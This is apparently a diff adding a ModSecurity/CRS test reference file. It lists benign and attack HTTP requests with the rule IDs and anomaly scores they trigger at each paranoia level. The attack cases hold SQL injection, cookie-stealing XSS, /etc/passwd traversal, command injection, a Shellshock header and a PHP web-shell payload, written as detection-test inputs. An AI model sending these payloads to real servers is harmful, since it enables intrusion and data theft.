@@ -1,0 +1,981 @@
+# libmodsecurity 3.0.19 with the pinned CRS. Format: FORMAT. Written by ci/reference/run.sh.
+case plain get
+kind ordinary
+request GET /index.html 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 4
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+case query with several arguments
+kind ordinary
+request GET /search?q=blue+shoes&page=2&sort=price&lang=en 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 4
+ids 920273 949110
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [5]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+case cookies
+kind ordinary
+request GET /account 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Cookie session=8f3a9c1e5b7d; theme=dark; lang=en-GB
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 4
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+case form login
+kind ordinary
+request POST /login 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Content-Type application/x-www-form-urlencoded
+header Content-Length 45
+body username=alice&password=correct+horse+battery
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 4
+ids 920273 949110
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [10]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+case json-like text in a form value
+kind ordinary
+request POST /settings 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Content-Type application/x-www-form-urlencoded
+header Content-Length 54
+body prefs=%7B%22theme%22%3A%22dark%22%2C%22size%22%3A12%7D
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids 942200 942340 949110
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 3
+ids 942200 942340 942431 942490 949110
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [8]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [18]
+is detection_inbound_anomaly_score [18]
+level 4
+ids 920273 942200 942340 942431 942432 942490 949110
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [8]
+is inbound_anomaly_score_pl4 [13]
+is blocking_inbound_anomaly_score [31]
+is detection_inbound_anomaly_score [31]
+case long path
+kind ordinary
+request GET /shop/catalogue/garden/furniture/chairs/folding/wooden/2026/summer/items/overview.html 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 4
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+case utf-8 value
+kind ordinary
+request GET /search?city=Z%C3%BCrich&name=Ren%C3%A9e 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids 920272 949110
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [15]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 4
+ids 920272 920273 949110
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [15]
+is inbound_anomaly_score_pl4 [10]
+is blocking_inbound_anomaly_score [25]
+is detection_inbound_anomaly_score [25]
+case api call with a token header
+kind ordinary
+request GET /api/v1/orders/12345 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept application/json
+header Authorization Bearer 4f9d2c7a1b8e4d6f9a3c5e7b2d1f8a6c
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 4
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+case form comment
+kind ordinary
+request POST /comments 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Content-Type application/x-www-form-urlencoded
+header Content-Length 61
+body title=Delivery&text=The+parcel+arrived+on+Tuesday.+Thank+you.
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 4
+ids 920273 949110
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [10]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+case image with a version
+kind ordinary
+request GET /static/img/logo.png?v=3.2.1 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept image/avif,image/webp,*/*
+level 1
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 2
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 3
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+level 4
+ids
+is inbound_anomaly_score_pl1 [0]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [0]
+is detection_inbound_anomaly_score [0]
+case sql injection in the query
+kind attack
+request GET /item?id=1%27+OR+%271%27%3D%271 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids 942100 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+level 2
+ids 932240 942100 942133 942180 942330 942370 942390 942520 942521 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [40]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [45]
+is detection_inbound_anomaly_score [45]
+level 3
+ids 932240 932350 942100 942133 942180 942330 942370 942390 942511 942520 942521 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [40]
+is inbound_anomaly_score_pl3 [10]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [55]
+is detection_inbound_anomaly_score [55]
+level 4
+ids 920273 932240 932350 942100 942133 942180 942330 942370 942390 942432 942511 942520 942521 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [40]
+is inbound_anomaly_score_pl3 [10]
+is inbound_anomaly_score_pl4 [8]
+is blocking_inbound_anomaly_score [63]
+is detection_inbound_anomaly_score [63]
+case sql injection in the form body
+kind attack
+request POST /login 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Content-Type application/x-www-form-urlencoded
+header Content-Length 64
+body username=admin%27+UNION+SELECT+password+FROM+users--+&password=x
+level 1
+ids 942100 942190 942270 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 2
+ids 942100 942180 942190 942200 942260 942270 942440 942480 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [25]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [40]
+is detection_inbound_anomaly_score [40]
+level 3
+ids 942100 942180 942190 942200 942260 942270 942440 942480 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [25]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [40]
+is detection_inbound_anomaly_score [40]
+level 4
+ids 920273 942100 942180 942190 942200 942260 942270 942432 942440 942480 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [25]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [13]
+is blocking_inbound_anomaly_score [53]
+is detection_inbound_anomaly_score [53]
+case sql injection in a cookie
+kind attack
+request GET / 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Cookie id=1+AND+SLEEP(5)--+
+level 1
+ids 942100 942160 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 2
+ids 942100 942150 942160 942300 942410 942440 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [20]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [35]
+is detection_inbound_anomaly_score [35]
+level 3
+ids 932350 933161 942100 942150 942160 942300 942410 942440 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [20]
+is inbound_anomaly_score_pl3 [10]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [45]
+is detection_inbound_anomaly_score [45]
+level 4
+ids 932350 933161 942100 942150 942160 942300 942410 942421 942440 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [20]
+is inbound_anomaly_score_pl3 [10]
+is inbound_anomaly_score_pl4 [3]
+is blocking_inbound_anomaly_score [48]
+is detection_inbound_anomaly_score [48]
+case xss in the query
+kind attack
+request GET /search?q=%3Cscript%3Ealert(1)%3C%2Fscript%3E 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids 941100 941110 941160 941390 949110
+is inbound_anomaly_score_pl1 [20]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+level 2
+ids 941100 941110 941160 941320 941390 942131 942134 949110
+is inbound_anomaly_score_pl1 [20]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [30]
+is detection_inbound_anomaly_score [30]
+level 3
+ids 941100 941110 941160 941320 941390 942131 942134 942431 949110
+is inbound_anomaly_score_pl1 [20]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [3]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [33]
+is detection_inbound_anomaly_score [33]
+level 4
+ids 920273 941100 941110 941160 941320 941390 942131 942134 942431 942432 949110
+is inbound_anomaly_score_pl1 [20]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [3]
+is inbound_anomaly_score_pl4 [8]
+is blocking_inbound_anomaly_score [41]
+is detection_inbound_anomaly_score [41]
+case xss in a header
+kind attack
+request GET / 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Referer http://example.com/<script>alert(document.cookie)</script>
+level 1
+ids 941110 941160 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 2
+ids 941101 941110 941160 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 3
+ids 932237 941101 941110 941160 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+level 4
+ids 932237 941101 941110 941160 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+case path traversal in the path
+kind attack
+request GET /static/..%2f..%2f..%2fetc%2fpasswd 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids 930100 930110 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 2
+ids 930100 930110 932236 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 3
+ids 930100 930110 932236 932237 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+level 4
+ids 930100 930110 932236 932237 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+case path traversal in a file name
+kind attack
+request POST /upload 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Content-Type multipart/form-data; boundary=----boundary7d1a
+header Content-Length 154
+body ------boundary7d1a\r\nContent-Disposition: form-data; name="file"; filename="../../../etc/passwd"\r\nContent-Type: text/plain\r\n\r\nhello\r\n------boundary7d1a--\r\n
+level 1
+ids 930100 930110 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 2
+ids 930100 930110 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 3
+ids 920272 930100 930110 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 4
+ids 920272 920273 930100 930110 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [5]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+case command injection in the form body
+kind attack
+request POST /ping 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Content-Type application/x-www-form-urlencoded
+header Content-Length 36
+body host=127.0.0.1%3Bcat+%2Fetc%2Fpasswd
+level 1
+ids 930120 932160 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [10]
+is detection_inbound_anomaly_score [10]
+level 2
+ids 930120 932160 932236 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 3
+ids 930120 932160 932236 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 4
+ids 920273 930120 932160 932236 949110
+is inbound_anomaly_score_pl1 [10]
+is inbound_anomaly_score_pl2 [5]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [10]
+is blocking_inbound_anomaly_score [25]
+is detection_inbound_anomaly_score [25]
+case command injection in a header
+kind attack
+request GET / 1.1
+header Host example.com
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header User-Agent () { :;}; /bin/bash -c 'id'
+level 1
+ids 932170 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [5]
+is detection_inbound_anomaly_score [5]
+level 2
+ids 932161 932170 932239 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 3
+ids 932161 932170 932237 932239 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+level 4
+ids 932161 932170 932237 932239 949110
+is inbound_anomaly_score_pl1 [5]
+is inbound_anomaly_score_pl2 [10]
+is inbound_anomaly_score_pl3 [5]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [20]
+is detection_inbound_anomaly_score [20]
+case php injection in the query
+kind attack
+request GET /index.php?page=%3C%3Fphp+system(%24_GET%5B%27c%27%5D)%3B+%3F%3E 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+level 1
+ids 933100 933130 933160 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 2
+ids 933100 933130 933160 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [0]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [15]
+is detection_inbound_anomaly_score [15]
+level 3
+ids 933100 933130 933160 933161 933190 942431 942460 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [16]
+is inbound_anomaly_score_pl4 [0]
+is blocking_inbound_anomaly_score [31]
+is detection_inbound_anomaly_score [31]
+level 4
+ids 920273 933100 933130 933160 933161 933190 942431 942432 942460 949110
+is inbound_anomaly_score_pl1 [15]
+is inbound_anomaly_score_pl2 [0]
+is inbound_anomaly_score_pl3 [16]
+is inbound_anomaly_score_pl4 [8]
+is blocking_inbound_anomaly_score [39]
+is detection_inbound_anomaly_score [39]
+case php file name in an upload
+kind attack
+request POST /upload 1.1
+header Host example.com
+header User-Agent Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0
+header Accept text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+header Content-Type multipart/form-data; boundary=----boundary7d1a
+header Content-Length 144
+body ------boundary7d1a\r\nContent-Disposition: form-data; name="file"; filename="shell.php"\r\nContent-Type: text/plain\r\n\r\nhello\r\n------boundary7d1a--\r\n
+level 1
+ids 933110 949110
+is inbound_anomaly_score_pl1 [5]
